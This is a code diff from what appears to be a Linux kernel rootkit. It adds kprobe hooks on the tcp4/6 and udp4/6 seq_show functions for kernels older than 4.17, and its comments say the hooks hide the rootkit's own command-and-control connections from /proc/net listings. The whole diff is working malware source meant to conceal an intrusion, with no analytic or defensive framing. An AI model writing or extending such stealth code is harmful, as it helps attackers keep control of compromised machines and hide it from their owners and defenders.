@@ -610,10 +610,64 @@ static struct ftrace_hook hooks[] = {
     HOOK("unix_seq_show", hooked_unix_seq_show, &orig_unix_seq_show),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/* v8.8 (N1): <4.17 kprobe NCH_KPRE backend.
+ *
+ * tcp4/6_seq_show, udp4/6_seq_show take (struct seq_file *seq, void *v)
+ * — regs->di=seq, regs->si=v. The 'v' parameter is either
+ * SEQ_START_TOKEN (1UL) or a 'struct sock *'. If the sock matches our
+ * C2 connection, skip the entry (NCH_HIDE_ZERO → caller sees 0
+ * = "entry written, continue" → proc/net/tcp never emits the line).
+ *
+ * No sleeping, no user-space copies — only struct-field reads on a
+ * kernel sock pointer already reference-counted by the seq_file walk.
+ * Safe from INT3/kprobe pre_handler context (preempt disabled).
+ */
+static int hook_tcp4_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
+}
+
+static int hook_tcp6_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
+}
+
+static int hook_udp4_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
+}
+
+static int hook_udp6_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("tcp4_seq_show", hook_tcp4_seq_show_kp, NULL),
+    HOOK("tcp6_seq_show", hook_tcp6_seq_show_kp, NULL),
+    HOOK("udp4_seq_show", hook_udp4_seq_show_kp, NULL),
+    HOOK("udp6_seq_show", hook_udp6_seq_show_kp, NULL),
+};
 #endif
 
 notrace int hiding_tcp_init(void)
